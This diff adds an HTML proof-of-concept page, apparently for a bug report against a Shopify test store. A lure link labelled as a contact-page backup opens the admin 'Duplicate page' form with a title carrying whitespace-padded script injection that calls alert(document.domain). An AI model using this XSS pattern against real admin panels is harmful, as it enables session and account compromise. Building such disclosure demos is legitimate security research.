@@ -1,0 +1,11 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset="utf-8"><title>Contact page check</title>
+<style>body{font:18px sans-serif;margin:60px;max-width:760px}a{display:inline-block;padding:14px 22px;background:#008060;color:#fff;border-radius:8px;text-decoration:none}a.c{background:#666}</style>
+<h1>Your contact page</h1>
+<p>Security research demo for our own test store xenoids-sh4-b. The link opens the store's admin with the title of the "Duplicate page" form filled in by this page.</p>
+<p><a id="go" href="#">Make a backup of your contact page</a></p>
+<p><a id="ctl" class="c" href="https://admin.shopify.com/store/xenoids-sh4-b/pages/171104960591/duplicate?pageTitle=Contact">Control: plain title</a></p>
+<script>
+var title='Contact'+' '.repeat(165)+'<script>alert(document.domain)<\/script>';
+document.getElementById('go').href='https://admin.shopify.com/store/xenoids-sh4-b/pages/171104960591/duplicate?pageTitle='+encodeURIComponent(title);
+</script>
